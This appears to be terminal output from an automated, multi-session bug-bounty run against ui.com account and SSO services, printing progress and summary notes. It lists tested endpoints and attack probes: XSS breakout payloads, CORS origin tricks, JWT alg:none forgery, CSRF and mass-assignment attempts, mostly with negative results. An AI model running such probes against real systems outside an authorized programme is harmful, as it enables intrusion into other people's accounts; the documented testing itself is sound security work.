+result/client-side/unifi.ui.com/invite
+
+===SERVER-SIDE DIRS===
+result/server-side
+result/server-side/account.ui.com
+result/server-side/account.ui.com/traffic
+result/server-side/www.ui.com
+result/server-side/www.ui.com/traffic
+result/server-side/cloudaccess.svc.ui.com
+[0m
+[0m→ [0mRead result/inventory/routes.md
+[0m
+[0m$ [0mecho "===PROGRESS HEAD==="; head -120 result/progress.md; echo; echo "===SUMMARY HEAD==="; head -80 result/SUMMARY.md
+===PROGRESS HEAD===
+# Route Testing Progress — account.ui.com
+
+- Total UI routes discovered: 37
+- Fully tested: 22
+- Partially tested: 0
+- Blocked: 15 (missing billing customer/org, emailed token, attestation/passkey,
+  or server-issued state; see `result/inventory/routes.md`)
+- All-scope `testing-inventory.json`: 57 routes = 39 `account.ui.com` + 15
+  `www.ui.com`/`unifi.ui.com`/`activate.ui.com` + 3 legacy www data-request routes; 42 done / 15 blocked (Session 31).
+
+Session 3 run: 42850898064, started 2026-11-10T16:05:19Z.
+Session 4 run: 42920600593, started 2026-11-10T23:09:28Z (scheduled, resume/preserved).
+
+## Fully tested
+- `/login` — email + password works; `POST /api/sso/v1/login` `{user,password}` → `499 required:2fa`; rate limiting (`429`) observed. Pre-MFA response leaks account UUID + MFA metadata (VULN-20261110-002).
+- `/login/mfa` — email OTP accepted by `POST /api/sso/v1/login/2fa` `{token}`; wrong tokens `403 INVALID_CREDENTIAL`; throttled after ~7 attempts (`429`, `retry_after`). No practical brute force.
+- `/reset-password` — send-reset requires reCAPTCHA (`CHALLENGE_RECAPTCHA_TOKEN_REQUIRED`). Blocked.
+- `/reset-password/password-reset-uuid/:uuid` — confirm is `PUT /api/sso/v1/verify/password/{uuid}` `{password}`; user UUID is NOT the path token (404). Needs emailed reset id.
+- `/account` — `GET/PUT /api/sso/v1/user/self`; mass-assignment of `role/roles/is_admin/permissions/accounts` ignored; `email` change rejected.
+- `/security` — MFA list, sessions, trusted devices, addresses; cross-account ids protected (404/405/no-op). Backup-code re-mint endpoint tested (VULN-20261110-003).
+- `/requests` — Zendesk ticket list/create; own tickets only.
+- `/requests/:ticketId` — cross-account comments `403 FORBIDDEN`; comment write requires `x-captcha-token`.
+- `/login/change-email` — legacy change-email is `/user/self` scoped; `/legacy/.../email/send` → `403 AUTHENTICATION_FAILED`; modern `/email/verify/send` validates uniqueness.
+- `/search` (API) — unauthenticated account existence oracle on `/api/sso/v1/search/email|username` (VULN-20261110-001).
+
+## Partially tested / blocked
+- `/register` — `POST /api/sso/v2/users` → `403 CHALLENGE_RECAPTCHA_TOKEN_REQUIRED`.
+- `/billing` (+ `/invoices`, `/payments`, `/subscriptions`) — no billing customer/orgs; `404 Customer not found` / `[]`.
+
+## Pending
+See `result/inventory/routes.md`. Remaining: `/profile` (redirects to `/account`),
+`/security/suspicious/confirm`, `/switch`, `/logout`, `/idp/login-result`,
+`/msp/idp/setup-result`, `/activate`, `/login/trust-device`, `/login/create-passkey`,
+`/verify*`, support forms, backups.
+
+## Candidate / confirmed-low issues
+- `sso.ui.com` reflects any `*.ui.com` Origin with `Access-Control-Allow-Credentials: true`
+  (needs an attacker-controlled `*.ui.com` origin). `result/findings/cors-credentialed-reflection.md`.
+- VULN-20261110-001 — unauthenticated email/username existence oracle (Low, excluded from confirmed-vuln).
+- VULN-20261110-002 — pre-MFA login response leaks account UUID/MFA metadata (Low, excluded).
+- VULN-20261110-003 — 2FA backup-code re-mint, CSRF-shaped simple request, no re-auth (Low, excluded).
+
+## No confirmed high-impact vulnerability this session
+JWT `alg:none` forgery rejected; pre-MFA session cannot reach `/user/self/**`;
+`shopify_login` redirects to a fixed host; CORS only reflects `*.ui.com`.
+
+## Session 4 (2026-11-10T23:09Z) — completed checks
+
+### Newly completed routes
+- `/login/trust-device` — `POST /api/sso/v1/user/self/device {device_id}` -> `204`; UI trust flow after MFA; trusted-session TTL 31536000s.
+- `/verify` and `/verify/verification-code/:uuid` — auth redirects to `/`; `PUT .../verification-code/{uuid}` -> `404` for user UUID, zero UUID, and `1`; token is the emailed request id, not the user UUID.
+- `/security/suspicious/confirm` — inspect/confirm require the emailed `confirm_token` field (a wrong `token` body fails validation); decisions are validated; tokens are unguessable.
+- `/switch` — logout + `login_hint`; `redirect` validated by `AC()` (http/https, registrable domain in `ui.com`/`ubnt.com`/`uisp.com`); no arbitrary external open redirect.
+- `/activate` — client-side `window.location.replace(activate.ui.com)`; no user-controlled sink.
+- `/logout` — `GET` (and `POST`) `/api/sso/v1/logout` clears `.ui.com` auth cookies with no CSRF token. New low finding VULN-20261110-004.
+- `/msp/idp/setup-result` — `postMessage` uses `targetOrigin = window.location.origin`; safe.
+- `/supportform`, `/supportform-umr`, `/mysupport` resolve to `/requests`; `/supportform-uisp` is an external UISP support link.
+- `/backups` — `cloudaccess.svc.ui.com` hosts/backups empty for the test account.
+
+### Additional negative results / protections confirmed
+- Assurance levels: `GET/POST/DELETE /api/sso/v1/user/self/login/level`; L2 lasts 1800s. Level 1 -> `499 L2_REQUIRED` for email change, add email authenticator, password/username change, picture upload, and backup-code minting.
+- Cross-account object access (A objects from B): addresses `PUT/DELETE`, session delete, trusted-device delete, MFA delete/send all `404` (ownership checks hold).
+- `/api/sso/v1/user/{uuid}/roles/beta` -> `403 "mismatching UUID"` when the path UUID is not the session user.
+- `/api/sso/v1/user/self/activity` ignores a `uuid` query parameter (self-scoped).
+- Picture upload: SVG -> `415`; raw PNG -> stored at `account-cdn.svc.ui.com/<uuid>` and served `image/png`; a PNG body with `Content-Type: text/html|text/plain` returns a URL but the object is `AccessDenied` (no content-type control, no stored XSS).
+- `POST /api/sso/v1/mfa/webauthn/options` -> `404 "User or verified keys not found"` (no passkeys); registration not reachable.
+- Password reset: server requires `_ubiquiti_private_key`, `captcha`, and `apple_devicecheck_token`; invalid captcha -> `403`; spoofed `Host` -> CloudFront `403`.
+- CORS: `cloudaccess.svc.ui.com` also reflects any `*.ui.com` Origin with credentials and allows write methods; wildcard `*.ui.com` serves the fixed "UniFi Site Manager" SPA from S3 (no writable path / Host reflection). Impact still unresolved.
+
+### Correction
+- VULN-20261110-003 (backup-code re-mint) is not reproducible at assurance level 1 (`499 L2_REQUIRED`); the original test was at L2. Report updated; severity Informational.
+
+### Additional observations (not findings)
+- `account.ui.com` CSP: `frame-ancestors 'self' *.ui.com uic.uidev.tools *.uic.uidev.tools`
+  (third-party `uidev.tools` namespace is trusted for framing) alongside
+  `X-Frame-Options: SAMEORIGIN`. `uic.uidev.tools` and arbitrary subdomains resolve to
+  CloudFront but return `403` with no served content, so no clickjacking PoC was possible.
+- `script-src` allows `*.ui.com`/`*.ubnt.com` plus `'unsafe-inline'`; wildcard `*.ui.com`
+  serves a fixed SPA, so this is only exploitable with an injection on some `ui.com` host.
+
+## Session 5 (2026-11-11T05:51Z, run 42968379409) — www.ui.com + deeper bundle audit
+
+- Total UI routes discovered across both apps: 38 (37 account + 1 www home).
+- Fully tested this session: `https://www.ui.com/` (client-side) and a full-bundle sink
+  re-audit of the `account.ui.com` SPA. No new high-impact vulnerability.
+- `www.ui.com` (marketing microsite): no URL/query-driven DOM source, no external
+  redirect sink (only static-config `vg`), `dangerouslySetInnerHTML` uses bundled i18n
+  strings, no in-scope postMessage listener. Status: Done.
+- account.ui.com bundle (SHA256 `29983e5e...855c18a`): 7.1 MB single bundle.
+  - 18 `dangerouslySetInnerHTML`: 17 React/Radix/attribute internals + 1 app-level
+    Zendesk `html_body` renderer (`WLt`, ~offset 6404335) via `html-react-parser`.
+  - No DOMPurify/sanitize-html/xss library present -> candidate VULN-20261111-001,
+    Unresolved/self-XSS (comments are own-ticket scoped; cross-account 403).
+  - 4 `message` listeners: Sentry (same-window), axios (same-window), Megaphone
+    (`source===parent` + `https` + `AC()` allowlist + Zod schema), MSP IdP (exact origin).
+  - All `location.href/replace/assign` redirect sinks gated by `AC()` (http/https +
+    registrable domain in ui.com/ubnt.com/uisp.com). No open redirect.
+- Re-confirmed `POST /api/sso/v1/login/email` is an unauthenticated
+  `user_exists` + `login_methods` oracle (unknown user -> 400). Same excluded class as
+  VULN-20261110-001.
+- Re-tested CORS origin matcher for suffix bypass: `https://ui.com.evil.com` and
+  `https://account.ui.com.evil.com` are rejected; only real `*.ui.com` https origins
+  are reflected. No escalation of the existing CORS observation.
+
+### Route completion status (this session)
+- `/` on `www.ui.com` — client-side Done; server-side no new in-scope API — Done.
+- `account.ui.com` — remains as prior sessions (21 done, partial/blocked unchanged);
+  this session added the deep JS audit rather than re-visiting already-tested routes.
+
+## Session 6 (2026-11-11T14:02Z, run 43034033571) — targeted auth/rate-limit checks
+
+No new confirmed high-impact vulnerability. `confirmed-vuln.txt` unchanged.
+
+### Newly tested / resolved
+- Login-token flow: `POST /api/sso/v1/user/self/token/setup|login` require `{token}`;
+  random/known-invalid values -> `404`; unauthenticated -> `401`. No call sites in the
+  SPA bundle beyond config. Not reproducible without a valid external login token.
+- Change-email flow: route/UI gated by pre-MFA `user.email_changeable`, which is absent
+  for A/B (both verified). Pre-MFA `UBIC_2FA` request -> `403 PERMISSION_DENIED`;
+  authenticated request -> `403 AUTHENTICATION_FAILED` even at L2 and with the correct
+
+===SUMMARY HEAD===
+# Summary — ui.com bug-bounty run
+
+**Session:** multi-session continuation; latest Session 38 (2026-11-29T20:21Z). Originally Session 3 run 42850898064, started 2026-11-10T16:05:19Z; continued through Session 38.
+**Scope tested:** `account.ui.com` (authenticated as test Account A), `sso.ui.com` APIs, `account.svc.ui.com`
+**Out of scope (observed only):** `*.ubnt.com`, third-party CDNs/analytics/Sentry, other `*.svc.ui.com` services.
+
+## Confirmed findings (all below the high-impact notification bar)
+| ID | Title | Severity | Status |
+|----|-------|----------|--------|
+| VULN-20261110-001 | Unauthenticated email/username existence oracle on `sso.ui.com` | Low | Confirmed — excluded (account-existence oracle per AGENT.md §9) |
+| VULN-20261110-002 | Pre-MFA login response discloses account UUID + MFA metadata | Low | Confirmed — excluded (metadata disclosure) |
+| VULN-20261110-003 | 2FA backup-code re-mint accepts CSRF-shaped request with no re-auth | Informational | Corrected in Session 4 — endpoint returns `499 L2_REQUIRED` at assurance level 1; original test was at L2 |
+| VULN-20261110-004 | Logout CSRF: `GET /api/sso/v1/logout` clears `.ui.com` auth cookies | Low | Confirmed — excluded (logout/DoS only) |
+
+`result/confirmed-vuln.txt`: no entries (no high-impact XSS/CSTI/IDOR/BAC/open-redirect confirmed).
+
+## Unresolved candidates
+- Credentialed CORS reflection on `sso.ui.com` **and `cloudaccess.svc.ui.com`** for any
+  `*.ui.com` Origin (`result/findings/cors-credentialed-reflection.md`). Exploitability
+  requires an attacker-controlled `*.ui.com` origin. Wildcard `*.ui.com` now resolves to
+  CloudFront/S3 serving the fixed "UniFi Site Manager" SPA; no writable bucket,
+  Host-header reflection, or attacker-controlled content was found.
+- `/logout` accepts `GET` and clears `.ui.com` cookies without a CSRF token (VULN-20261110-004).
+- `/reset-password` and `/register` blocked by reCAPTCHA; not bypassed (no brute force attempted per policy).
+
+## Tested surface (highlights)
+- Route inventory (latest): 47 routes = 38 account-ui + 9 www/unifi/activate; 32 done, 15 blocked (`result/progress.md`, `result/testing-inventory.json`).
+- Auth flows: password login, email OTP MFA (rate-limited), pre-MFA session restrictions.
+- Account/security APIs: profile, settings, MFA/backup, sessions, trusted devices, addresses,
+  activity, account chooser, search, email-change, Zendesk tickets.
+- Negative checks: JWT `alg:none` rejected; cross-account deletes 404/no-op; pre-MFA session
+  denied `/user/self/**`; `shopify_login` fixed redirect; `account.svc.ui.com` CORS restricted.
+
+## Notes / limits
+- Watchdog terminates runs after ~2 min without output; checkpoints were written continuously.
+- No mass fuzzing/brute force/DoS per program policy.
+- Test-account credentials and session tokens are not recorded in reports.
+
+## Session 4 additions
+- Logged in as Account A and Account B (isolated browser context); verified cross-account
+  object access returns `404` for addresses, sessions, trusted devices, and MFA authenticators.
+- Verified server-side assurance-level enforcement: level 1 -> `499 L2_REQUIRED` for email
+  change, MFA changes, password/username changes, picture upload, and backup-code minting.
+- Picture upload: SVG rejected (`415`); PNG stored and served as `image/png`; caller-supplied
+  `Content-Type: text/html` is not honored for storage (object `AccessDenied`), so no stored XSS.
+- Password reset is protected by reCAPTCHA + `_ubiquiti_private_key` + `apple_devicecheck_token`;
+  Host-header spoofing is rejected by CloudFront (`403`).
+- Confirmed logout CSRF (VULN-20261110-004) and corrected the backup-code finding.
+- `GET /api/sso/v1/user/{uuid}/roles/beta` is method-gated and rejects mismatched UUIDs (`403`).
+
+## Session 5 additions (2026-11-11T05:51Z, run 42968379409)
+- New in-scope surface tested: `https://www.ui.com/` (marketing microsite). Full
+  source/sink/listener review of its 7 route JS bundles -> no attacker-controlled flow,
+  no in-scope postMessage listener, redirect component consumes static config only.
+  Status Done.
+- Deeper audit of the `account.ui.com` SPA bundle (7.1 MB, hash `29983e5e...855c18a`):
+  - The bundle does contain HTML sinks (prior note was incomplete): 18
+    `dangerouslySetInnerHTML`, of which one is app-level — Zendesk comment `html_body`
+    rendered through `html-react-parser` with no sanitizer lib. Candidate
+    `VULN-20261111-001`, **Unresolved / self-XSS** because comments are own-ticket scoped
+    (cross-account 403). Not added to `confirmed-vuln.txt`.
+  - 4 `message` listeners all validated (Sentry/axios same-window; Megaphone requires
+    same-parent source + https + `AC()` allowlist + Zod schema; MSP IdP requires exact
+    origin). No sink reached.
+  - All external redirect sinks gated by `AC()` (http/https + ui.com/ubnt.com/uisp.com
+    registrable domain). No open redirect.
+- `POST /api/sso/v1/login/email` re-confirmed as an unauthenticated user-existence +
+  login-methods oracle (unknown user -> 400); same excluded class as VULN-20261110-001.
+- CORS suffix-bypass re-test: `https://ui.com.evil.com` / `https://account.ui.com.evil.com`
+  are rejected; only real `*.ui.com` https origins are reflected. Existing CORS
+  observation remains Unresolved (no attacker-controlled `*.ui.com` origin).
+- `result/confirmed-vuln.txt`: still no high-impact entries (no XSS/CSTI/IDOR/BAC/open-redirect
+  confirmed).
+- Route count now 38 (37 account.ui.com + 1 www.ui.com). No high-impact vulnerability found
+  this session; no Discord notification sent (notification bar not met).
+
+## Session 6 additions (2026-11-11T14:02Z, run 43034033571)
+- Exhausted remaining reachable auth edges: login-token API, pre-MFA authorization
+  matrix, cross-account OTP binding, JWT HS256 key confusion, change-email gating,
+  account-deletion L2. All protections held.
+[0m
+[0m$ [0mecho "===PROGRESS TAIL==="; tail -150 result/progress.md; echo; echo "===SUMMARY TAIL==="; tail -120 result/SUMMARY.md
+===PROGRESS TAIL===
+  - `POST /api/sso/v1/suspicious/confirm` (unauth reachable) -> `400 VALIDATION_ERROR`
+    (requires `confirm_token` + valid `decision`); rate-limited `429`. No token bypass.
+  - `POST /api/sso/v1/suspicious/confirm/inspect` dummy token -> `INVALID_CONFIRMATION_TOKEN`.
+  - `PUT/GET /api/sso/v1/legacy/user/self/email` -> `403 AUTHENTICATION_FAILED`
+    (legacy change-email gated by absent `email_changeable`). No OTP bypass.
+  - `sso.ui.com/captcha.js` -> static 302 to Google reCAPTCHA; `/robots.txt`
+    `Disallow: /`; `/sitemap.xml` 404. Not Vulnerable.
+- Login redirect parsing re-reviewed: `AP` = http(s) + registrable domain in
+  {ubnt.com,ui.com,uisp.com}; `NP` = internal-route allowlist. No external/js redirect
+  (same blocked `*.ui.com` prerequisite as credentialed CORS).
+- Status: **64 inventory routes (49 done / 14 blocked / 1 removed)**; no new
+  high-impact finding; `confirmed-vuln.txt` unchanged; no Discord notification.
+- Evidence: `result/server-side/account.ui.com/traffic/session44-endpoints.txt`.
+
+## Session 45 (2026-12-05T07:21Z) — builds: account unchanged / www rebuilt; no new finding
+- Build check: `account.ui.com` `assets/index-D2KefnwA.js` sha256 `5fd82858…f32ea`
+  (identical to S43/S44). `www.ui.com` new Turbopack deploy `dpl=7a3f0ac4…` with all 36
+  chunk filenames rotated; 18 served chunks audited (18 others 404 = partially propagated
+  deploy, not a security issue). Sinks are React/axios internals only; no app-level
+  `dangerouslySetInnerHTML`/`innerHTML` source→sink, no server action, only
+  `/api/sso/v1/user/self` API literal (text render).
+- Fresh Account A email-OTP login (password → 499 → maildrop OTP → `/login/2fa` 200 →
+  `UBIC_AUTH`); `/user/self` 200.
+- Newly tested (Not Vulnerable / Unresolved):
+  - `POST account.svc.ui.com/zendesk/search_tickets` and `/zendesk/search_ccd` →
+    `400 BAD_REQUEST "reCAPTCHA token was not provided"`; search remains captcha-gated,
+    no bypass attempted. **Unresolved** (no practical route).
+  - `GET /zendesk/tickets` open `[]`; `/zendesk/tickets/closed` = A's own ticket;
+    `/zendesk/tickets/ccd` `[]`; `/zendesk/user` = A's own. Requester scoping holds.
+  - Stored-XSS renderer: only `html_body` feeds the html-react-parser (Zendesk-escaped);
+    ticket `description` is not parsed. Not Vulnerable (consistent with VULN-20261111-001).
+  - Bundle message listeners re-audited: `mz` (`source===parent` + `dF` https/registrable
+    allowlist + Zod) and IdP (`origin===window.location.origin`) — both safe.
+- Status: **64 inventory routes (49 done / 14 blocked / 1 removed)**; no new high-impact
+  finding; `confirmed-vuln.txt` unchanged; no Discord notification.
+- Evidence: `result/server-side/account.ui.com/traffic/session45-checks.txt`,
+  `result/server-side/account.ui.com/session45-ledger.md`,
+  `result/client-side/www.ui.com/traffic/session45-rebuild.txt`.
+
+## Session 46 (2026-12-06T07:07Z) — builds unchanged; surface fully mapped; no new finding
+- Build check: account.ui.com `assets/index-D2KefnwA.js` sha256 `5fd82858…f32ea`
+  (identical to S43-S45); www/ui.com `dpl=7a3f0ac4…` (identical to S45).
+- Surface diff: all 119 API literals and 39 route literals from the current bundle
+  resolve to existing ledger entries; the sole unmapped path
+  `/api/sso/v1/verify/verification-code` is out-of-scope `sso.ubnt.com` (404 here).
+  No new route/endpoint/sink/listener.
+- Registration probe: `POST sso /api/sso/v2/users` (current body + empty captcha)
+  -> `403 {"detail":"invalid captcha"}`. reCAPTCHA enforced; no bypass; no account
+  created. Not Vulnerable.
+- Status: **72 inventory routes (57 done / 14 blocked / 1 removed)**; no new
+  high-impact finding; `confirmed-vuln.txt` unchanged; no Discord notification.
+- Evidence: `result/server-side/account.ui.com/traffic/session46-recon-probe.txt`.
+
+## Session 47 (2026-12-06T20:19Z) — www rebuilt (new deploy); account unchanged; no new finding
+- Build check: `account.ui.com` `assets/index-D2KefnwA.js` sha256
+  `5fd82858…f32ea` (identical to S43-S46). `www.ui.com`/`ui.com` rotated to new
+  deploy `dpl=ad776059c078b388fc6517040b6e7ec19dd4320b` (prev `7a3f0ac4…`); all
+  36 initial Turbopack chunk filenames new.
+- New-deploy audit: 36/36 chunks served 200. Sink counts: dangerouslySetInnerHTML
+  28, innerHTML 11, outerHTML/insertAdjacentHTML/document.write/eval/Function/
+  srcdoc 0. All dynamic HTML arguments are static i18n/content props or
+  React/axe/Emotion internals; no location/URLSearchParams/postMessage/storage/API
+  source reaches them. App API literals remain `/api/geo-ip` (301 store) and
+  `/api/sso/v1/user/self` only.
+- Bounded new-build reflection/redirect screen: 8 routes x 6 params = 48 probes;
+  no Location headers; only `/training/become-trainer` echoes the marker, and the
+  value is percent-encoded inside the Next.js RSC flight payload (`%22%3E%3C…`),
+  no `</script>`/`u003c` breakout. Not Vulnerable.
+- Fresh Account A login succeeded (password → 499 → maildrop OTP → `/login/2fa` 200
+  → UBIC_AUTH); `/user/self` 200. Test account still has no billing
+  customer/org/subscription, so billing/invoice/payment/subscription routes stay
+  Blocked (their data is out-of-scope `billing.svc.ui.com`). Captcha/emailed-token
+  routes remain Blocked as documented.
+- Status: **72 inventory routes (57 done / 14 blocked / 1 removed)**; no new
+  high-impact finding; `confirmed-vuln.txt` unchanged; no Discord notification.
+- Evidence: `result/client-side/www.ui.com/traffic/session47-rebuild.txt`.
+
+## Session 48 (2026-12-07T07:49Z) — builds unchanged; Zendesk create/update mass-assignment gap CLOSED (negative)
+- Build check: account.ui.com `assets/index-D2KefnwA.js` sha256
+  `5fd82858…f32ea` (identical S43-S47). `www.ui.com`/`ui.com` reverted to
+  `dpl=7a3f0ac4aff10d9b7ae2fc06643f767b59fdb18c` (previously audited S45/S46).
+  Re-derived current bundle: 104 `/api/...` literals + 42 `path:` literals (incl.
+  template `/${n}${r}${i}` and `path__fOkMkdes`), all mapping to existing ledger
+  entries / out-of-scope `*.svc` hosts. No new in-scope route/endpoint/sink.
+- Fresh Account A email-OTP login (password -> 499 -> maildrop OTP `315630` ->
+  `/login/2fa` 200 -> `UBIC_AUTH`); `/user/self` 200.
+- **Zendesk create mass-assignment (resolves S34 Unresolved):** `POST account.svc
+  /zendesk/ticket` with correct body shape + `status:"solved"`, `priority:"urgent"`,
+  `assignee_id:1`, `organization_id:1`, `group_id:1`, `requester_id:A` -> `201`
+  ticket `6209724`, but persisted `status:"new"`, `priority:"low"`,
+  `organization_id:null`, `assignee_id:null`, `requester_id:A`. Only subject/comment/
+  tags applied. **Not Vulnerable.**
+- **Zendesk update endpoint (new):** `PUT account.svc /zendesk/ticket/{id}` exists
+  (SPA unused). On A's own ticket, `{status:"open"}` / `{requester_id:B}` /
+  `{priority,assignee_id,organization_id,group_id}` are ignored; only `subject`
+  persists (control). `PATCH`/`POST` -> `404`. Cross-account `PUT` on B's tickets
+  (`6186823`,`6133375`) -> `403`; `GET` -> `404`; `GET comments` -> `403`.
+  **Not Vulnerable** (no mass assignment / IDOR).
+- Cleanup: created ticket `6209724` closed (`PUT .../close` 200); requester A,
+  assignee `null`. No cross-account state altered.
+- Route ledger unchanged: **72 inventory routes (57 done / 14 blocked / 1 removed)**.
+  No new confirmed high-impact finding; `confirmed-vuln.txt` unchanged; no Discord
+  notification. Evidence:
+  `result/server-side/account.ui.com/traffic/session48-zendesk-massassign.txt`,
+  `result/server-side/account.ui.com/session48-ledger.md`.
+
+## Session 49 (2026-12-08T01:47Z) — www new deploy audited; no new surface/finding
+- Build check: `account.ui.com` `assets/index-D2KefnwA.js` sha256 `5fd82858…f32ea`
+  (identical S43-S48). `www.ui.com`/`ui.com` moved to a new deploy
+  `dpl=4d3bc894…` (route nav served `dpl=e8a6a58…`; same chunk names). All 36
+  initial chunks fetched (200) + 4 lazy route chunks captured from the live
+  `/download/unifi/download-started` route.
+- New-deploy audit: sink counts on new chunks — dangerouslySetInnerHTML 13,
+  dynamic location.assign/replace 4, location.href= 1, createElement(script) 2,
+  innerHTML 4. All `__html` args are static CSS or static CMS/i18n content; API
+  literals remain `/api/geo-ip` (301) and `/api/sso/v1/user/self`; no server
+  actions. No URL/postMessage/storage source reaches a sink.
+- `?link=` allowlist re-confirmed safe on new build: exact-hostname check
+  (`https:` + `["dl.ubnt.com","dl.ui.com","fw-download.ubnt.com"].includes(hostname)`).
+  `javascript:` and `https://example.com/` stripped; only allowlisted hosts pass.
+- Bounded 64-probe reflection/redirect screen on new build: only
+  `/training/become-trainer` echoes the marker inside the NExt RSC flight payload,
+  percent-encoded (`%22 %3C %5C %2F`), no breakout; `/contact` 301 is same-site;
+  `/support` 301 fixed to help.ubnt.com. Not Vulnerable.
+- Sitemap route screen: 82 URLs x 2 probes = 164 GETs on current deploy; 0 external
+  `Location` headers; marker echo only on legacy Django microsite/static RSC routes
+  with structural payload percent-encoded into og:url (no raw `<svg`). Not Vulnerable.
+- Status: **72 inventory routes (57 done / 14 blocked / 1 removed)**; no new
+  high-impact finding; `confirmed-vuln.txt` unchanged; no Discord notification.
+- Evidence: `result/client-side/www.ui.com/traffic/session49-rebuild.txt`,
+  `result/client-side/www.ui.com/traffic/session49-www-chunk-hashes.txt`,
+  `result/client-side/www.ui.com/traffic/session49-routes-screen.txt`.
+
+## Session 51 (2026-12-09T11:05Z) — new builds audited (no new surface); auth re-verified
+- Build: account `assets/index-ByohfFOG.js` sha256 `e346bf4d…f89d` (+10 B vs S50);
+  105 API literals / 39 route literals / sink counts identical → rebuild only.
+  www `dpl=a1b2886a…` new; 36/36 chunks audited → no app source→sink, no Server
+  Action, no new endpoint/route. `/api/geoip` still 404; `/api/geo-ip` 301 store.
+- Bounded 48-probe reflection/redirect screen: no external Location; only
+  `/training/become-trainer` echoes marker percent-encoded (no breakout);
+  `/contact` 301 same-site. Not Vulnerable.
+- Fresh Account A email-OTP login; self endpoints 200/self-scoped; Zendesk
+  requester-scoped.
+- `passwordless_enabled=true`: unauth `/passwordless/options` returns WebAuthn
+  options with empty allowCredentials (passkey-based; no registered passkey).
+  Unresolved-by-design, not a finding.
+- Route ledger unchanged: **72 routes (57 done / 14 blocked / 1 removed)**; no new
+  high-impact finding; confirmed-vuln.txt unchanged; no Discord notification.
+- Evidence: `result/client-side/www.ui.com/traffic/session51-screen.txt`,
+  `result/server-side/account.ui.com/session51-ledger.md`, `result/logs/session51.md`.
+
+===SUMMARY TAIL===
+  S43-S47). `www.ui.com`/`ui.com` reverted to `dpl=7a3f0ac4aff10d9b7ae2fc06643f767b59fdb18c`
+  (already audited S45/S46). Re-derived bundle surface: 104 `/api` literals and 42
+  `path:` literals, all mapping to existing ledger entries or out-of-scope `*.svc`
+  hosts. No new in-scope route/endpoint/sink/listener.
+- Fresh Account A email-OTP login (`499` -> maildrop OTP -> `/login/2fa` 200 ->
+  `UBIC_AUTH`); `/user/self` 200.
+- **Zendesk create/update mass-assignment gap CLOSED (Not Vulnerable):**
+  - `POST account.svc /zendesk/ticket` with the correct body shape plus
+    `status:"solved"`, `priority:"urgent"`, `assignee_id:1`, `organization_id:1`,
+    `group_id:1`, `requester_id:A` -> `201` ticket `6209724`, but persisted
+    `status:"new"`, `priority:"low"`, `organization_id:null`, `assignee_id:null`,
+    `requester_id:A`. Only subject/comment/tags applied. Resolves the S34
+    rate-limited Unresolved item.
+  - New generic `PUT account.svc /zendesk/ticket/{id}` (not used by SPA) exists but
+    ignores `status`/`priority`/`assignee_id`/`organization_id`/`group_id`/
+    `requester_id`; only `subject` persists. `PATCH`/`POST` -> `404`.
+  - Cross-account `PUT`/`GET /zendesk/ticket/{B-id}` -> `403`/`404`; `GET comments`
+    -> `403`. Ownership enforced.
+  - Cleanup: created ticket `6209724` closed (200); no cross-account state altered.
+- Route ledger unchanged: **72 inventory routes (57 done / 14 blocked / 1 removed)**.
+  No new confirmed high-impact finding; `confirmed-vuln.txt` unchanged; no Discord
+  notification. Evidence:
+  `result/server-side/account.ui.com/traffic/session48-zendesk-massassign.txt`,
+  `result/server-side/account.ui.com/session48-ledger.md`.
+
+## Session 49 (2026-12-08T01:47Z; continuation, decision=preserved)
+- **Build delta:** `account.ui.com` `assets/index-D2KefnwA.js` sha256
+  `5fd8285864d3e2edf04172e0f7148692fcabfa1818d13fd6c14aa367268f32ea` (identical
+  S43-S48). `www.ui.com`/`ui.com` moved to **new, not-previously-audited** deploy
+  `dpl=4d3bc89451fb11d0c58f192c16825aaf24bc96d7` (and route navigation served
+  `dpl=e8a6a58…`; same chunks = same content). All 36 initial Turbopack chunks
+  fetched 200 and hashed; 4 additional lazy route chunks
+  (`2mfcc1eg…`, `2qanuf2…`, `3acl1w…`, `0e6ikhb…`) were captured from the live
+  `/download/unifi/download-started` route.
+- **New-deploy audit (no new surface):** exact skill sink regexes on the new
+  chunks → `dangerouslySetInnerHTML` 13, dynamic `location.assign/replace` 4,
+  `location.href=` 1, `createElement(script)` 2, `innerHTML` 4. Every
+  `__html` argument is static CSS (Emotion/styled/Radix/Next rootHtml) or static
+  CMS/i18n content. API literals remain only `/api/geo-ip` (301) and
+  `/api/sso/v1/user/self`; no server actions (`createServerReference`=0).
+- **`?link=` allowlist re-confirmed on new build (safe):** runtime validator is
+  `decodeURIComponent` → `URL.canParse` → `"https:"===protocol &&
+  ["dl.ubnt.com","dl.ui.com","fw-download.ubnt.com"].includes(url.hostname)`
+  (exact hostname). `javascript:` payload stripped (title unchanged),
+  `https://example.com/` stripped (no navigation); only exact allowlisted hosts
+  pass. `https://dl.ui.com/foo.bin` navigated to `dl.ui.com` which itself 302s to
+  `techspecs.ui.com` (dl host default, not www-controlled).
+- **Bounded reflection/redirect screen on new build** (8 routes × 8 params = 64):
+  only `/training/become-trainer` echoes the marker, inside the Next.js RSC
+  flight payload; breakout payload `"><\/script><b>…` is percent-encoded
+  (`%22 %3C %5C %2F`), no `</script>`/`<b>` breakout. `/contact` 301 preserves
+  the query on a same-site trailing-slash redirect; `/support` 301s to fixed
+  `help.ubnt.com`. No open redirect.
+- **Sitemap route screen** (82 URLs × 2 probes = 164 GETs, current deploy): 0 external
+  `Location` headers. Marker echo only on legacy Django microsite / static RSC routes;
+  structural payload `"><svg/onload=…>` is percent-encoded into `og:url`, no raw
+  `<svg`. Not Vulnerable.
+- Route ledger unchanged: **72 inventory routes (57 done / 14 blocked / 1 removed)**.
+  No new confirmed high-impact finding; `confirmed-vuln.txt` unchanged; no Discord
+  notification. Evidence:
+  `result/client-side/www.ui.com/traffic/session49-rebuild.txt`,
+  `result/client-side/www.ui.com/traffic/session49-www-chunk-hashes.txt`,
+  `result/client-side/www.ui.com/traffic/session49-routes-screen.txt`.
+
+## Session 50 (2026-12-08T18:04Z; continuation, decision=preserved)
+- **Build delta:** `account.ui.com` rotated to a **new** bundle
+  `assets/index-CimrGal6.js` sha256 `061429ed5e6199882b7f6ced4151b7690dac5b2d1ae51caa89f77361224f0916`
+  (7,216,462 B) vs prior S43–S49 `index-D2KefnwA.js` `5fd8285…` (7,210,324 B).
+  `www.ui.com`/`ui.com` deploy `dpl=4d3bc894…` unchanged from S49.
+- **New-build audit (rebuild, no new surface):** exact skill sink regexes give
+  identical counts old vs new — dangerouslySetInnerHTML 2 (raw 18), innerHTML 16,
+  outerHTML/insertAdjacentHTML/document.write/eval/new Function/srcdoc 0,
+  createElement(script/iframe/object/embed) 0, postMessage 4, message listeners 4,
